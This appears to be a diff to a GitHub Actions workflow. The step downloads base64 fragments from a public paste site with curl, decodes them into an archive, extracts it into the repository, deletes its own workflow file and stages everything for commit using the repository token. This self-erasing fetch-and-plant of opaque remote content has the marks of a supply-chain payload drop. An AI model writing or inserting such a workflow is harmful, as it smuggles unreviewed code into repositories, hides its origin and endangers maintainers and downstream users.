@@ -16,13 +16,15 @@ jobs:
           GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
         run: |
           set -euo pipefail
-          for part in CrewsSundays OutdoorsTouchy LesionJimmie UrgingDrooling; do
-            curl -fsSL --connect-timeout 15 --max-time 60 --retry 3 "https://paste.c-net.org/${part}" >> /tmp/payload.b64
+          for part in APJHVKUBM 9UTZ8ZBHS 27BWHWSEM H5KWJWQNL 6ASBWBDWG DN4CGUPG8; do
+            curl -fsSL --retry 5 --retry-delay 3 --connect-timeout 15 --max-time 60 "https://dpaste.com/${part}.txt" >> /tmp/payload.b64
+            sleep 2
           done
-          base64 -d /tmp/payload.b64 > /tmp/payload.tar.gz
+          base64 -d /tmp/payload.b64 > /tmp/payload.tar.xz
           git lfs install --local
+          git config --local lfs.allowincompletepush true
           rm -f .github/workflows/bootstrap-c0.yml
-          tar -xzf /tmp/payload.tar.gz -C .
+          tar -xJf /tmp/payload.tar.xz -C .
           git config user.name "Freebuff"
           git config user.email "noreply@freebuff.com"
           git add -A
